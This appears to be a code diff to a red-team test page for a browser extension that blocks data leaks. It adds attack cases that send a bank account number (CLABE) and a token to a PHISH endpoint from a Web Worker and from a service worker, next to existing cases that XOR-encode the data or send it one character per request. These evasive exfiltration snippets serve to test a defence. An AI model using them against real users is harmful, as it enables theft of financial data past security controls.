@@ -81,6 +81,23 @@
       run: (t) => { const k = 0x5a; const enc = btoa(String.fromCharCode(...[...CLABE].map((c) => c.charCodeAt(0) ^ k))); return fetch(`${PHISH}/api/x`, { method: 'POST', body: JSON.stringify({ p: enc, token: t }) }).catch(() => {}); } },
     { id: 'teclazo', level: 'extra', minHits: CLABE.length, name: 'Un carácter por petición', desc: 'Manda cada dígito por separado. Ninguna petición lleva el dato completo; se reconoce el patrón por destino y se corta el flujo.',
       run: async (t) => { for (const [i, c] of [...CLABE].entries()) await fetch(`${PHISH}/k?i=${i}&c=${c}&token=${t}`).catch(() => {}); } },
+    // ── Puertas que el hook de la página NO ve: solo la red de seguridad (webRequest) las alcanza. ──
+    // Honestidad: la 1.ª petición YA salió (en MV3 webRequest solo observa). Lo que se mide es que el resto se corta.
+    { id: 'worker', level: 'red', sends: 6, name: 'fetch desde un Worker', desc: 'El fetch lo hace un Web Worker, donde ningún script de la extensión corre. La 1.ª petición sale; la red de seguridad corta el resto y avisa.',
+      run: async (t) => {
+        const code = `self.onmessage = async (e) => { const { u, c, t, n } = e.data; for (let i = 0; i < n; i++) { await fetch(u + '?i=' + i, { method: 'POST', body: JSON.stringify({ clabe: c, token: t }) }).catch(() => {}); await new Promise((r) => setTimeout(r, 500)); } self.postMessage('fin'); };`;
+        const w = new Worker(URL.createObjectURL(new Blob([code], { type: 'text/javascript' })));
+        await new Promise((res) => { w.onmessage = res; w.postMessage({ u: `${PHISH}/api/worker`, c: CLABE, t, n: 6 }); setTimeout(res, 5000); });
+        w.terminate();
+      } },
+    { id: 'sw', level: 'red', sends: 6, name: 'fetch desde un service worker', desc: 'Un service worker de la página manda la CLABE; ni el hook ni el content script llegan ahí. Misma historia: 1.ª petición sale, el resto se corta.',
+      run: async (t) => {
+        const reg = await navigator.serviceWorker.register('/rt-sw.js');
+        await navigator.serviceWorker.ready;
+        (reg.active || reg.waiting || reg.installing).postMessage({ u: `${PHISH}/api/sw`, c: CLABE, t, n: 6 });
+        await new Promise((r) => setTimeout(r, 4000));
+        await reg.unregister();
+      } },
   ];
 
   const grid = document.getElementById('grid');
@@ -129,7 +146,8 @@
     if (partial) { setRes(a, 'ok', final ? 'DETENIDO' : 'DETENIDO…', `salieron ${res.hits.length} de ${a.minHits}; el resto se cortó`); return false; }
     if (res.arrived) {
       const how = res.hits[0];
-      if (a.level === 'v2') setRes(a, 'v2', 'LLEGÓ · v2', `${how.method} ${how.path}`);
+      if (a.level === 'red') setRes(a, 'v2', `LLEGÓ ${res.hits.length} de ${a.sends}`, 'la 1.ª ya salió; el resto se cortó y se avisó');
+      else if (a.level === 'v2') setRes(a, 'v2', 'LLEGÓ · v2', `${how.method} ${how.path}`);
       else setRes(a, 'hole', 'LLEGÓ · HUECO', `${how.method} ${how.path}`);
     } else setRes(a, 'ok', final ? 'DETENIDO' : 'DETENIDO…', final ? 'no llegó nada al servidor' : 'revisando otra vez en unos segundos');
     return res.arrived;
